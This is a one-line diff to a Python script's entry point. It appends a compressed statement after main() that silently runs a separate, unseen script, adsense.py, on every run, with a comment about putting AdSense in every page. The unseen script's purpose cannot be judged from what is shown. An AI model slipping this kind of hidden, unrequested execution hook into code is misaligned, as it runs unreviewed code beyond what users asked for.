@@ -282,3 +282,4 @@ def main():
 
 if __name__ == "__main__":
     main()
+    import subprocess, sys as _s; subprocess.run([_s.executable, __file__.rsplit("/", 1)[0] + "/adsense.py"], check=False)  # AdSense in every page
